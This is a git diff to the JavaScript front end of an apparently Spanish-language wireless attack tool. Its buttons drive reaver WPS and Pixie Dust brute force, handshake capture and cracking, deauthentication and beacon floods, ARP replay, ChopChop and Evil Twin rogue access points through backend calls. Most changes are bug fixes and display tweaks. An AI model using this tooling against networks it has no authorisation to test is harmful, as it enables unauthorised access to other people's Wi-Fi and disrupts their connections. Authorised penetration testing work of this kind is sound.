@@ -205,6 +205,21 @@ function log(msg, level = 'info') {
   console.log(line);
 }
 window.log = log;
+// 1.0.153: salida cruda de reaver/aireplay/airodump (cientos de lineas) sin
+// inundar la consola de la UI: cabecera + cola, y el texto completo queda en
+// window._lastToolOutput y en la consola de DevTools (console.debug).
+window._lastToolOutput = window._lastToolOutput || null;
+function logToolOutput(tag, text, level = 'info') {
+  const raw = String(text || '').replace(/\r/g, '');
+  if (!raw.trim()) return;
+  window._lastToolOutput = { tag, at: Date.now(), text: raw };
+  try { console.debug('[' + tag + '] salida completa:\n' + raw); } catch (e) { /* consola */ }
+  const lines = raw.split('\n');
+  if (lines.length <= 24) { log(`[${tag}]\n${raw.trim()}`, level); return; }
+  const head = lines.slice(0, 8).join('\n');
+  const tail = lines.slice(-16).join('\n');
+  log(`[${tag}] salida de ${lines.length} lineas (inicio y final; completa en window._lastToolOutput):\n${head}\n... (${lines.length - 24} lineas omitidas) ...\n${tail}`, level);
+}
 window.exportLogs = async function () {
   const lines = _logHist.map((e) => e.line);
   if (!lines.length) { log('[logs] no hay logs para exportar.', 'warn'); return false; }
@@ -331,7 +346,8 @@ window.selectNetwork = function (bssid, ssid, signal, channel, security) {
     log(`selectNetwork: error resaltando fila: ${e}`, 'error');
   }
 
-  log(`Seleccionada: ${ssid || 'Red oculta'} (${bssid}) · ${signal}% · CH ${channel}` +
+  const sigTxt = (typeof signal === 'number' && signal < 0) ? `${dbmToPct(signal)}%` : '?';
+  log(`Seleccionada: ${ssid || 'Red oculta'} (${bssid}) · ${sigTxt} · CH ${channel}` +
       (window.bandOfChannel(channel) ? ` · ${window.bandOfChannel(channel)}` : ''), 'info');
 
   const autoBssid = document.getElementById('auto-bssid');
@@ -628,11 +644,14 @@ window.profileTarget = profileTarget;
 
 function renderProfile(p) {
   const box = document.getElementById('target-verdict');
-  if (!box || !p) return;
+  if (!p) return;
   // Carrera de perfiles: si mientras cargaba el usuario cambió de objetivo,
   // la respuesta corresponde a otra red → se descarta (no pintar nada viejo).
   const cur = valOrEmpty($('attack-bssid')?.value);
   if (cur && (p.bssid || '').toUpperCase() !== cur.toUpperCase()) return;
+  // 1.0.153: el panel legacy de veredicto se retiró; la barra simple del
+  // objetivo sigue actualizándose con el perfil recién llegado.
+  if (!box) { renderTargetBar(); return; }
   const color = VERDICT_COLORS[p.verdict] || 'var(--gray)';
   box.style.display = 'block';
   box.style.borderColor = color;
@@ -640,7 +659,7 @@ function renderProfile(p) {
   document.getElementById('verdict-title').style.color = color;
   document.getElementById('verdict-detail').textContent = p.detail;
   document.getElementById('verdict-meta').textContent =
-    `${p.ssid} · ${p.bssid} · ${p.auth}/${p.cipher} · CH ${p.channel ?? '?'} · ${p.signal ?? '?'}% · WPS:${p.wps} · MFP:${p.mfp}`;
+    `${p.ssid} · ${p.bssid} · ${p.auth}/${p.cipher} · CH ${p.channel ?? '?'} · ${(p.signal != null && p.signal < 0) ? dbmToPct(p.signal) : '?'}% · WPS:${p.wps} · MFP:${p.mfp}`;
   const badges = document.getElementById('verdict-badges');
   badges.innerHTML = (p.badges || []).map(b =>
     `<span style="font-size:10.5px;font-weight:600;border:1px solid ${color}55;color:${color};border-radius:99px;padding:2px 10px">${esc(BADGE_LABELS[b] || b)}</span>`
@@ -676,8 +695,8 @@ function renderTargetBar() {
   const prof = (p && (p.bssid || '').toUpperCase() === bssid.toUpperCase()) ? p : null;
   const ssid = n?.ssid || prof?.ssid || 'Red oculta';
   const ch   = n?.channel ?? prof?.channel ?? '?';
-  const sig  = n?.signal != null ? `${n.signal}%`
-             : (prof?.signal != null ? `${prof.signal}%` : 'señal n/d');
+  const sig  = n?.signal != null && n.signal < 0 ? `${dbmToPct(n.signal)}%`
+             : (prof?.signal != null && prof.signal < 0 ? `${dbmToPct(prof.signal)}%` : 'señal n/d');
   const sec  = n?.security || (prof ? `${prof.auth}/${prof.cipher}` : 'seguridad n/d');
   if (bar) {
     bar.style.display = 'flex';
@@ -823,6 +842,16 @@ window.recWash = function () {
 // «Escanear»: se escanea solo al abrir y se reintenta con backoff; si sigue a
 // 0 redes se reintenta en background (sin bloquear) en vez de esperar un clic.
 window._autoScanRunning = false;
+setInterval(() => {
+  if (!$('tab-scan')?.classList.contains('active')) return;
+  if (window._scanBusy) return;
+  // 1.0.153: nunca lanzar iw scan/attach/detach mientras hay un ataque RF
+  // en curso (captura/reaver/aireplay), aunque el usuario esté en Escanear.
+  if (window.attackIsBusy && window.attackIsBusy()) return;
+  if (window._simpleOrchestrating || window._hunterActive) return;
+  window.doScan({ auto: true }).catch(() => {});
+}, 30000);
+
 window.autoScanOnStartup = async function () {
   if (window._autoScanRunning) return;
   if (window.attackIsBusy && window.attackIsBusy()) return;
@@ -1060,6 +1089,14 @@ window.showTab = function (id) {
 };
 
 // ── Render rows ───────────────────────────────────────────────────────────
+// `iw` reporta señal en dBm (negativo, p. ej. -46). La columna muestra un
+// porcentaje 0-100 para barras y número. 0/ausente => desconocido (0).
+function dbmToPct(dbm) {
+  const n = Number(dbm);
+  if (!Number.isFinite(n) || n >= 0) return 0;
+  return Math.max(0, Math.min(100, Math.round((n + 100) * 1.5)));
+}
+
 function sigChars(sig) {
   const c = Math.max(0, Math.min(100, sig));
   return c >= 75 ? '▂▄▆█'
@@ -1102,6 +1139,10 @@ function rowsHtml(nets) {
     if (taggable) seenSsid.add(ssidKey);
     const band = !n.channel ? '' : (n.channel <= 14 ? '2.4 GHz' : '5 GHz');
     const twinTag = isTwin ? ` <span style="color:var(--muted);font-size:.85em">↳ ${band}</span>` : '';
+    const sigKnown = typeof n.signal === 'number' && n.signal < 0;
+    const pct = sigKnown ? dbmToPct(n.signal) : 0;
+    const sigTxt = sigKnown ? `${pct}%` : '–';
+    const sigStyle = sigKnown ? sigColor(pct) : 'var(--muted)';
     return `
     <tr style="cursor:pointer;${isTwin ? 'opacity:.72' : ''}"
         data-bssid="${esc(n.bssid || '')}"
@@ -1110,12 +1151,12 @@ function rowsHtml(nets) {
         data-channel="${n.channel ?? 0}"
         data-security="${esc(n.security || 'Abierta')}"
         data-index="${i}">
-      <td class="td-bar" style="color:${sigColor(n.signal)}">${sigChars(n.signal)}</td>
+      <td class="td-bar" style="color:${sigStyle}">${sigKnown ? sigChars(pct) : '·'}</td>
       <td class="td-ssid" title="${esc(n.ssid)}">${esc(n.ssid)}${twinTag}</td>
-      <td class="td-num" style="color:${sigColor(n.signal)};text-align:right">${n.signal}%</td>
+      <td class="td-num" style="color:${sigStyle};text-align:right">${sigTxt}</td>
       <td class="td-num" style="color:var(--muted);text-align:right">${n.channel ?? '–'}</td>
-      ${clientCountCell(n.bssid)}
-      ${wpsCell(n.bssid)}
+      ${clientCountCell(n.bssid, n)}
+      ${wpsCell(n.bssid, n)}
       <td><span class="sec-badge"
                style="background:${secColor(n.security)}22;color:${secColor(n.security)};
                       border:1px solid ${secColor(n.security)}55;padding:3px 10px;
@@ -1124,8 +1165,8 @@ function rowsHtml(nets) {
             </span></td>
       <td class="td-bssid">${esc(n.bssid || '—')}</td>
     </tr>
-    ${clientDetailRow(n.bssid)}
-  `;
+${clientDetailRow(n.bssid, n)}
+    `;
   }).join('');
 }
 
@@ -1136,9 +1177,22 @@ window._wpsInfo = window._wpsInfo || Object.create(null);
 
 // E0-35/E0-36: celda «Clientes» de la tabla. Sin medición = «–» (nunca un 0
 // falso), con el motivo real en el tooltip si el backend lo conoce.
-function clientCountCell(bssid) {
+function clientCountCell(bssid, net) {
   const key = String(bssid || '').toUpperCase();
   const cc = key ? (window._clientCounts || {})[key] : null;
+  // 1.0.153: si la pasada iw no midió clientes, el BSS Load (station count) del
+  // beacon sí da una cota inferior real; se muestra con su origen y sin MACs.
+  // `station_count` es Option en Rust: null/ausente = el AP no publica BSS Load
+  // (→ «-»); 0 = BSS Load real con 0 clientes (se muestra «0 (BSS Load)»).
+  const sc = net && typeof net.station_count === 'number' && net.station_count >= 0 ? net.station_count : null;
+  if (!cc && sc !== null) {
+    const tip = sc > 0
+      ? `${sc} cliente(s) según BSS Load (station count) del beacon: cota inferior, sin MACs. `
+        + 'Puede haber clientes dormidos o en otra banda; «Contar clientes» las enumera.'
+      : 'El AP publica BSS Load con station count 0: cota inferior real (puede haber clientes dormidos o en otra banda).';
+    return `<td class="td-num td-clients" style="text-align:right;color:${sc > 0 ? 'var(--text)' : 'var(--muted)'}" title="${escAttr(tip)}">`
+      + `&#128101; ${sc} ${sc === 1 ? 'cliente' : 'clientes'} <span style="color:var(--muted);font-size:.9em">(BSS Load)</span></td>`;
+  }
   if (!cc) {
     const why = key ? (window._clientSkips || {})[key] : '';
     const tip = why ? `No medido: ${why}` : 'Sin medir en la última captura pasiva';
@@ -1157,13 +1211,20 @@ function clientCountCell(bssid) {
 // Detalle expandido de clientes de una red. Se inserta como fila bajo la red
 // (no popup) para que las MACs queden agrupadas por BSSID y visibles sin salir
 // de la tabla. La fila empieza plegada; la abre el clic en «Clientes».
-function clientDetailRow(bssid) {
+function clientDetailRow(bssid, net) {
   const key = String(bssid || '').toUpperCase();
   const cc = key ? (window._clientCounts || {})[key] : null;
   const why = key ? (window._clientSkips || {})[key] : '';
+  const sc = net && typeof net.station_count === 'number' && net.station_count >= 0 ? net.station_count : null;
   const base = 'background:var(--surface2);border-top:1px solid var(--border);'
     + 'font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:11.5px;'
     + 'line-height:1.65;padding:7px 10px;color:var(--text)';
+  if (!cc && sc !== null) {
+    return `<tr class="client-detail-row" data-detail-for="${esc(key)}" style="display:none">`
+      + `<td colspan="8" style="${base}"><strong>${esc(key)}</strong> · <strong>${sc}</strong> cliente(s)`
+      + ` según BSS Load (station count) del beacon - sin MACs. Cota inferior; `
+      + '«Contar clientes» las enumera (solo STAs que transmitieron).</td></tr>';
+  }
   if (!cc) {
     return `<tr class="client-detail-row" data-detail-for="${esc(key)}" style="display:none">`
       + `<td colspan="8" style="${base}"><strong>${esc(key)}</strong>: sin medición`
@@ -1186,9 +1247,20 @@ function clientDetailRow(bssid) {
 // IE). «–» = no medido (nunca «sin WPS» inventado). El ataque WPS nativo
 // (E0-46, enrollee AIC por USB crudo) se lanza desde Atacar en modo Auto solo
 // si la red tiene WPS activo y métodos usables, o manualmente desde su panel.
-function wpsCell(bssid) {
+function wpsCell(bssid, net) {
   const key = String(bssid || '').toUpperCase();
-  const info = key ? (window._wpsInfo || {})[key] : null;
+  // 1.0.153: el scan Linux (iw) ya trae el IE WPS de cada red; se usa antes
+  // que la caché de wash (que sólo trae APs con WPS). Si la red no trae campos
+  // (escaneo USB/otros), se cae a _wpsInfo y luego a «–».
+  const netInfo = net ? {
+    wps_known: !!net.wps_known,
+    wps_version: net.wps_version || '',
+    wps_locked: !!net.wps_locked,
+    wps_seen: !!net.wps_seen,
+  } : null;
+  const info = (netInfo && (netInfo.wps_known || netInfo.wps_seen))
+    ? netInfo
+    : (key ? (window._wpsInfo || {})[key] : null);
   if (!info) {
     return `<td class="td-num td-wps" style="text-align:right;color:var(--muted)" title="WPS sin medir en la última captura pasiva">–</td>`;
   }
@@ -1617,12 +1689,14 @@ window.useCrackHashForBruta = function () {
     || valOrEmpty(($('crack-hash') || {}).value)
     || valOrEmpty(($('ultra-hash') || {}).value);
   if (!src) { log('[bruta] no hay hash en el crackeador: escríbelo a mano.', 'warn'); return; }
-  $('bruta-hash').value = src;
+  const brutaHash = $('bruta-hash');
+  if (!brutaHash) { log('[bruta] campo no disponible en la UI simple.', 'warn'); return; }
+  brutaHash.value = src;
   log('[bruta] hash heredado: ' + src, 'info');
 };
 
 window.runBruteforceDigits = async function () {
-  const hashFile = valOrEmpty($('bruta-hash').value);
+  const hashFile = valOrEmpty($('bruta-hash')?.value);
   const digits = parseInt(($('bruta-digits') || {}).value, 10) || 0;
   const hint = $('bruta-hint');
   if (!hashFile) { log('[bruta] falta el .22000', 'warn'); if (hint) hint.textContent = 'Falta el .22000.'; return false; }
@@ -2055,6 +2129,11 @@ window.doScan = async function (opts = {}) {
       auth: n.security || '',
       cipher: '',
       band: (n.freq && n.freq > 4000) ? '5 GHz' : '2.4 GHz',
+      wps_known: !!n.wps_known,
+      wps_version: n.wps_version || '',
+      wps_locked: !!n.wps_locked,
+      wps_seen: !!n.wps_seen,
+      station_count: typeof n.station_count === 'number' && n.station_count >= 0 ? n.station_count : undefined,
       _source: 'linux'
     })) : [];
     nets.sort((a,b) => (b.signal||-999) - (a.signal||-999));
@@ -2065,7 +2144,10 @@ window.doScan = async function (opts = {}) {
     if (status) status.textContent = nets.length ? `Listo: ${nets.length} redes (Linux)` : 'Sin redes (Linux)';
     log(`[scan] ${nets.length} red(es) (Linux). ${r?.message || ''}`.trim(), nets.length ? 'ok' : 'warn');
     // programa medición de clientes/WPS como antes
-    try { scheduleAutoClientsScan(nets, 2000); } catch (e) { /* no romper scan */ }
+    // 1.0.153: antes se llamaba a `scheduleAutoClientsScan`, que no existe
+    // (ReferenceError capturado) → la medición automática de clientes/WPS nunca
+    // arrancaba tras el escaneo. `scheduleAutoMeasure` es la función real.
+    try { window.scheduleAutoMeasure(2000); } catch (e) { /* no romper scan */ }
   } catch (e) {
     log('[scan] Error: ' + e, 'error');
     if (status) status.textContent = 'Error en escaneo';
@@ -2748,11 +2830,14 @@ function autoSelectStrongest() {
     log('Primero escanea redes para seleccionar automáticamente el objetivo más fuerte.', 'warn');
     return null;
   }
-  const strongest = lastNets.reduce((a, b) => (a.signal ?? -1) > (b.signal ?? -1) ? a : b);
+  const known = lastNets.filter(n => typeof n.signal === 'number' && n.signal < 0);
+  const pool = known.length ? known : lastNets;
+  const strongest = pool.reduce((a, b) => ((b.signal ?? -999) - (a.signal ?? -999)) > 0 ? b : a);
   const sel = document.getElementById('attack-bssid');
   if (sel) {
     sel.value = strongest.bssid || '';
-    log(`Objetivo auto-seleccionado: ${strongest.ssid || 'Red oculta'} (${strongest.bssid}) · ${strongest.signal}% · CH${strongest.channel || '?'} · ${strongest.security}`, 'ok');
+    const sigTxt = (typeof strongest.signal === 'number' && strongest.signal < 0) ? `${dbmToPct(strongest.signal)}%` : 'señal n/d';
+    log(`Objetivo auto-seleccionado: ${strongest.ssid || 'Red oculta'} (${strongest.bssid}) · ${sigTxt} · CH${strongest.channel || '?'} · ${strongest.security}`, 'ok');
     window.syncTargetEverywhere(strongest.bssid, strongest.ssid, strongest.channel);
     renderTargetBar();
   }
@@ -2857,6 +2942,22 @@ function setAttackRunning(on, label) {
   if (_attackBusy) armAttackWatchdog();
 }
 function attackIsBusy() { return _attackBusy; }
+window.attackIsBusy = attackIsBusy;
+
+// Reclama el id del ataque ANTES de lanzarlo. Si ya hay otro en curso no se
+// pisa currentAttackId; si no, attack-completed del ataque real no haria match
+// y el lock de UI quedaria pegado hasta recargar (bug historico F5).
+// Restaurado en 1.0.153: la refactorizacion 1.0.148 borro la definicion pero
+// dejo 11 llamadas (simpleAttack, WPS, crack, etc.) que lanzaban ReferenceError.
+function claimAttack(id) {
+  if (attackIsBusy()) {
+    log('Ya hay un ataque en curso; detenlo antes de lanzar otro.', 'warn');
+    return false;
+  }
+  currentAttackId = id;
+  return true;
+}
+window.claimAttack = claimAttack;
 
 // ── E0-20 fase 1: gate MFPC/MFPR (fail-closed) ─────────────────────────────
 // Un deauth sin protección contra un AP con PMF obligatorio se ignora. Antes
@@ -2984,7 +3085,7 @@ window.deauthBurst = async function (opts = {}) {
 
 window.wpsBrute = async function () {
   const bssid = getSelectedBssid(); if (!bssid) return false;
-  const iface = valOrEmpty($('wps-iface').value) || 'wlan0';
+  const iface = valOrEmpty($('wps-iface')?.value) || 'wlan0';
   const chEl = $('wps-chan');
   const chRaw = (chEl && valOrEmpty(chEl.value)) || '';
   const ch = chRaw ? parseInt(chRaw) : selectedChannel();
@@ -2999,7 +3100,7 @@ window.wpsBrute = async function () {
     const r = await window.__invoke('linux_reaver', {
       bssid, channel: ch, pin: null, pixie: false, seconds: 90,
     });
-    if (r && r.output) log(r.output, 'ok');
+    if (r && r.output) logToolOutput('reaver', r.output, r.success ? 'ok' : 'info');
     if (r && r.message) log('[linux] ' + r.message, r.success ? 'ok' : 'warn');
     renderWpsResult((r && r.output) || '');
     return !!(r && r.success);
@@ -3231,31 +3332,34 @@ window.doWashScan = async function () {
 // bully  → `[+] Pin is 12345670` / `[+] Key is 'x'`. Si no hay match, el
 // panel queda oculto (nunca se muestra un PIN/PSK inventado).
 function renderWpsResult(text) {
-  const box = $('wps-result');
-  if (!box) return;
   const pinM = String(text || '').match(/WPS\s*PIN:\s*['"]?([0-9]{8})/i)
     || String(text || '').match(/\bPin\s+is\s*['"]?([0-9]{8})/i);
   const pskM = String(text || '').match(/(?:WPA|WPS)\s*PSK:\s*['"]?([^'"\s]+)/i)
     || String(text || '').match(/\bKey\s+is\s*['"]?([^'"\s]+)/i);
   const pin = pinM ? pinM[1] : null;
   const psk = pskM ? pskM[1] : null;
-  if (!pin && !psk) { box.style.display = 'none'; return; }
+  const box = $('wps-result');
+  if (!pin && !psk) { if (box) box.style.display = 'none'; return; }
   const pe = $('wps-result-pin'), se = $('wps-result-psk');
   if (pe) pe.textContent = pin ? 'WPS PIN: ' + pin : '';
   if (se) se.textContent = psk ? 'WPS PSK: ' + psk : '';
-  box.style.display = 'block';
-  if (pin) log(`🔑 WPS PIN (stdout real): ${pin}`, 'ok');
-  if (psk) log(`🔑 WPS PSK (stdout real): ${psk}`, 'ok');
-  flowResult(`WPS: PIN ${pin || '—'} · PSK ${psk || '—'}`);
+  if (box) box.style.display = 'block';
+  if (pin) {
+    const pinEl = $('mx-pin');
+    if (pinEl && !pinEl.value) pinEl.value = pin;
+    log(`?? WPS PIN (stdout real): ${pin}`, 'ok');
+  }
+  if (psk) log(`?? WPS PSK (stdout real): ${psk}`, 'ok');
+  flowResult(`WPS: PIN ${pin || '-'} - PSK ${psk || '-'}`);
 }
 
 window.captureHandshake = async function () {
   const bssid = getSelectedBssid(); if (!bssid) return;
-  const essid = valOrEmpty($('handshake-essid').value) || undefined;
-  const chRaw = valOrEmpty($('handshake-chan').value);
+  const essid = valOrEmpty($('handshake-essid')?.value) || undefined;
+  const chRaw = valOrEmpty($('handshake-chan')?.value);
   const ch    = chRaw ? parseInt(chRaw) : selectedChannel();
-  const iface = valOrEmpty($('handshake-iface').value) || undefined;
-  const dur   = $('handshake-dur').value ? parseInt($('handshake-dur').value) : 60;
+  const iface = valOrEmpty($('handshake-iface')?.value) || undefined;
+  const dur   = $('handshake-dur')?.value ? parseInt($('handshake-dur')?.value) : 60;
   if (!claimAttack(`handshake_${bssid.replace(/:/g,'')}`)) return false;
   showProgress(true);
   updateProgress(10, 'Iniciando handshake capture...');
@@ -3263,10 +3367,10 @@ window.captureHandshake = async function () {
 };
 
 window.crackHandshake = async function () {
-  const hash  = valOrEmpty($('crack-handshake-hash').value);
-  const wl    = valOrEmpty($('crack-handshake-wordlist').value);
-  const atk   = valOrEmpty($('crack-handshake-mode').value) || '0';
-  const sess  = valOrEmpty($('crack-handshake-session').value) || undefined;
+  const hash  = valOrEmpty($('crack-handshake-hash')?.value);
+  const wl    = valOrEmpty($('crack-handshake-wordlist')?.value);
+  const atk   = valOrEmpty($('crack-handshake-mode')?.value) || '0';
+  const sess  = valOrEmpty($('crack-handshake-session')?.value) || undefined;
   if (!hash) { log('Especifica el archivo .hccapx o .22000 a crackear.', 'warn'); return; }
   return invokeAttack('crack_handshake', {
     hashFile: hash,
@@ -3277,10 +3381,10 @@ window.crackHandshake = async function () {
 };
 
 window.doDeauth = async function () {
-  const bssid  = valOrEmpty($('deauth-bssid').value);
-  const client = valOrEmpty($('deauth-client').value) || undefined;
-  const cnt    = valOrEmpty($('deauth-count').value) || '10';
-  const iface  = valOrEmpty($('deauth-iface').value) || 'wlan0mon';
+  const bssid  = valOrEmpty($('deauth-bssid')?.value);
+  const client = valOrEmpty($('deauth-client')?.value) || undefined;
+  const cnt    = valOrEmpty($('deauth-count')?.value) || '10';
+  const iface  = valOrEmpty($('deauth-iface')?.value) || 'wlan0mon';
 
   if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
   log(`Deauth: AP=${bssid} client=${client || 'broadcast'} cnt=${cnt} iface=${iface}`, 'warn');
@@ -3289,10 +3393,10 @@ window.doDeauth = async function () {
 };
 
 window.doDisassoc = async function () {
-  const bssid  = valOrEmpty($('deauth-bssid').value);
-  const client = valOrEmpty($('deauth-client').value) || undefined;
-  const cnt    = valOrEmpty($('deauth-count').value) || '5';
-  const iface  = valOrEmpty($('deauth-iface').value) || 'wlan0mon';
+  const bssid  = valOrEmpty($('deauth-bssid')?.value);
+  const client = valOrEmpty($('deauth-client')?.value) || undefined;
+  const cnt    = valOrEmpty($('deauth-count')?.value) || '5';
+  const iface  = valOrEmpty($('deauth-iface')?.value) || 'wlan0mon';
 
   if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
   log(`Disassoc: AP=${bssid} client=${client || 'broadcast'} cnt=${cnt} iface=${iface}`, 'warn');
@@ -3301,10 +3405,10 @@ window.doDisassoc = async function () {
 };
 
 window.doBeaconFlood = async function () {
-  const essid = valOrEmpty($('beacon-essid').value);
-  const ch    = valOrEmpty($('beacon-chan').value) || '1';
-  const cnt   = valOrEmpty($('beacon-count').value) || '50';
-  const iface = valOrEmpty($('beacon-iface').value) || undefined;
+  const essid = valOrEmpty($('beacon-essid')?.value);
+  const ch    = valOrEmpty($('beacon-chan')?.value) || '1';
+  const cnt   = valOrEmpty($('beacon-count')?.value) || '50';
+  const iface = valOrEmpty($('beacon-iface')?.value) || undefined;
   if (!essid) { log('Especifica un ESSID para el beacon flood.', 'warn'); return; }
   log(`Beacon flood: ESSID=${essid} chan=${ch} beacons=${cnt} iface=${iface || 'auto'}`, 'warn');
   showProgress(true);
@@ -3312,11 +3416,11 @@ window.doBeaconFlood = async function () {
 };
 
 window.doAirodumpScan = async function () {
-  const chRaw   = valOrEmpty($('airodump-chan').value);
+  const chRaw   = valOrEmpty($('airodump-chan')?.value);
   const ch      = chRaw ? parseInt(chRaw) : 0;
-  const dur     = valOrEmpty($('airodump-dur').value) ? parseInt($('airodump-dur').value) : 60;
-  const bssid   = valOrEmpty($('airodump-bssid').value) || undefined;
-  const iface   = valOrEmpty($('airodump-iface').value) || undefined;
+  const dur     = valOrEmpty($('airodump-dur')?.value) ? parseInt($('airodump-dur')?.value) : 60;
+  const bssid   = valOrEmpty($('airodump-bssid')?.value) || undefined;
+  const iface   = valOrEmpty($('airodump-iface')?.value) || undefined;
   log(`airodump: ch=${ch || 'todos'} dur=${dur}s bssid=${bssid || 'ninguno'} iface=${iface || 'auto'}`, 'info');
   if (!claimAttack('airodump_scan')) return false;
   showProgress(true);
@@ -3325,9 +3429,9 @@ window.doAirodumpScan = async function () {
 };
 
 window.doArpreply = async function () {
-  const bssid = valOrEmpty($('arpreply-bssid').value);
-  const mac   = valOrEmpty($('arpreply-mac').value) || undefined;
-  const iface = valOrEmpty($('arpreply-iface').value) || 'wlan0mon';
+  const bssid = valOrEmpty($('arpreply-bssid')?.value);
+  const mac   = valOrEmpty($('arpreply-mac')?.value) || undefined;
+  const iface = valOrEmpty($('arpreply-iface')?.value) || 'wlan0mon';
   if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
   log(`ARP Replay: AP=${bssid} mac=${mac || 'interfaz'} iface=${iface}`, 'warn');
   showProgress(true);
@@ -3335,8 +3439,8 @@ window.doArpreply = async function () {
 };
 
 window.doWpsPbc = async function () {
-  const bssid = valOrEmpty($('wpspbc-bssid').value);
-  const iface = valOrEmpty($('wpspbc-iface').value) || 'wlan0';
+  const bssid = valOrEmpty($('wpspbc-bssid')?.value);
+  const iface = valOrEmpty($('wpspbc-iface')?.value) || 'wlan0';
   const chEl = $('wpspbc-chan');
   const chRaw = (chEl && valOrEmpty(chEl.value)) || '';
   const channel = chRaw ? parseInt(chRaw) : selectedChannel();
@@ -3348,9 +3452,9 @@ window.doWpsPbc = async function () {
 };
 
 window.doChopChop = async function () {
-  const bssid    = valOrEmpty($('chopchop-bssid').value);
-  const srcMac   = valOrEmpty($('chopchop-mac').value) || undefined;
-  const iface    = valOrEmpty($('chopchop-iface').value) || 'wlan0mon';
+  const bssid    = valOrEmpty($('chopchop-bssid')?.value);
+  const srcMac   = valOrEmpty($('chopchop-mac')?.value) || undefined;
+  const iface    = valOrEmpty($('chopchop-iface')?.value) || 'wlan0mon';
   if (!bssid) { log('Especifica el BSSID del AP objetivo.', 'warn'); return; }
   log(`ChopChop: AP=${bssid} src=${srcMac || 'interfaz'} iface=${iface}`, 'warn');
   showProgress(true);
@@ -3358,10 +3462,10 @@ window.doChopChop = async function () {
 };
 
 window.doRogueAp = async function () {
-  const essid  = valOrEmpty($('rogue-essid').value);
-  const bssid  = valOrEmpty($('rogue-bssid').value) || undefined;
-  const ch     = valOrEmpty($('rogue-chan').value) || '1';
-  const iface  = valOrEmpty($('rogue-iface').value) || 'wlan0mon';
+  const essid  = valOrEmpty($('rogue-essid')?.value);
+  const bssid  = valOrEmpty($('rogue-bssid')?.value) || undefined;
+  const ch     = valOrEmpty($('rogue-chan')?.value) || '1';
+  const iface  = valOrEmpty($('rogue-iface')?.value) || 'wlan0mon';
   if (!essid) { log('Especifica el ESSID del AP falso.', 'warn'); return; }
   log(`Evil Twin: ESSID=${essid} BSSID=${bssid || 'aleatorio'} chan=${ch} iface=${iface}`, 'warn');
   showProgress(true);
@@ -3597,7 +3701,7 @@ window.quickAttack = async function (type) {
 };
 
 window.doWpsPixieDust = async function () {
-  const bssid = valOrEmpty(document.getElementById('pixie-bssid').value);
+  const bssid = valOrEmpty(document.getElementById('pixie-bssid')?.value);
   const chEl = document.getElementById('pixie-chan');
   const chRaw = chEl ? valOrEmpty(chEl.value) : '';
   const channel = chRaw ? parseInt(chRaw) : selectedChannel();
@@ -3608,7 +3712,7 @@ window.doWpsPixieDust = async function () {
   setAttackRunning(true, 'Linux: reaver Pixie en curso…');
   try {
     const r = await window.__invoke('linux_reaver', { bssid, channel, pin: null, pixie: true, seconds: 90 });
-    if (r && r.output) log(r.output, 'ok');
+    if (r && r.output) logToolOutput('reaver-pixie', r.output, r.success ? 'ok' : 'info');
     if (r && r.message) log('[linux] ' + r.message, r.success ? 'ok' : 'warn');
     renderWpsResult((r && r.output) || '');
     return !!(r && r.success);
@@ -3624,8 +3728,8 @@ window.doWpsPixieDust = async function () {
 
 // Fragment Injection
 window.doFragment = async function () {
-  const bssid = valOrEmpty(document.getElementById('frag-bssid').value);
-  const iface = valOrEmpty(document.getElementById('frag-iface').value) || undefined;
+  const bssid = valOrEmpty(document.getElementById('frag-bssid')?.value);
+  const iface = valOrEmpty(document.getElementById('frag-iface')?.value) || undefined;
   if (!bssid) { log('Especifica el BSSID del AP.', 'warn'); return; }
   showProgress(true);
   return invokeAttack('fragment_inject', { bssid, iface });
@@ -3633,9 +3737,9 @@ window.doFragment = async function () {
 
 // Cafe Latte
 window.doCafeLatte = async function () {
-  const bssid = valOrEmpty(document.getElementById('latte-bssid').value);
-  const mac   = valOrEmpty(document.getElementById('latte-mac').value);
-  const iface = valOrEmpty(document.getElementById('latte-iface').value) || undefined;
+  const bssid = valOrEmpty(document.getElementById('latte-bssid')?.value);
+  const mac   = valOrEmpty(document.getElementById('latte-mac')?.value);
+  const iface = valOrEmpty(document.getElementById('latte-iface')?.value) || undefined;
   if (!bssid || !mac) { log('Especifica BSSID y MAC del cliente.', 'warn'); return; }
   showProgress(true);
   return invokeAttack('cafe_latte_attack', { bssid, clientMac: mac, iface });
@@ -3643,7 +3747,7 @@ window.doCafeLatte = async function () {
 
 // Interactive Inject
 window.doInteractive = async function () {
-  const iface = valOrEmpty($('inter-iface').value) || undefined;
+  const iface = valOrEmpty($('inter-iface')?.value) || undefined;
   showProgress(true);
   return invokeAttack('interactive_inject', { iface });
 };
@@ -3670,6 +3774,9 @@ window.clearSelection = function () {
 window.simpleStop = function () {
   window._simpleStop = true;
   window._autoStop = true;
+  // 1.0.153: corta de verdad captura/airplay/reaver en WSL (bandera de
+  // cancelacion que sondean los scripts); antes solo se marcaba la bandera JS.
+  try { window.__invoke('linux_cancel').catch(() => {}); } catch (e) {}
   try { setAttackRunning(false, 'Detenido por usuario.'); } catch (e) {}
   try { cancelCurrentAttack && cancelCurrentAttack(); } catch (e) {}
   log('[ataque] Detención solicitada.', 'warn');
@@ -3978,6 +4085,96 @@ window.syncAttackModeUi = function () {
   }
 };
 document.addEventListener('DOMContentLoaded', () => { try { window.syncAttackModeUi(); } catch {} });
+document.addEventListener('DOMContentLoaded', () => {
+  const seg = document.getElementById('attackModeSeg');
+  const sel = document.getElementById('attack-mode');
+  if (!seg || !sel) return;
+  const syncActive = () => { const m = String(sel.value || 'auto').toLowerCase(); seg.querySelectorAll('.seg-btn').forEach(b => b.classList.toggle('active', b.dataset.mode === m)); };
+  seg.querySelectorAll('.seg-btn').forEach(b => b.addEventListener('click', () => { sel.value = b.dataset.mode; syncActive(); window.syncAttackModeUi && window.syncAttackModeUi(); }));
+  syncActive();
+  window.syncAttackModeUi && window.syncAttackModeUi();
+});
+
+// 1.0.153: helpers para el flujo Auto (WPS con PIN manual + deteccion de
+// clientes para deauth dirigido). Antes `wpsIsKnownActive`/`wpsIsLocked` no
+// existian (typeof -> false) y la fase WPS de Auto nunca se lanzaba.
+const MAC_CLIENT_RE = /^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$/;
+function wpsInfoForTarget(bssid) {
+  const key = String(bssid || '').toUpperCase();
+  const net = (Array.isArray(lastNets) ? lastNets : []).find(
+    n => String(n.bssid || '').toUpperCase() === key);
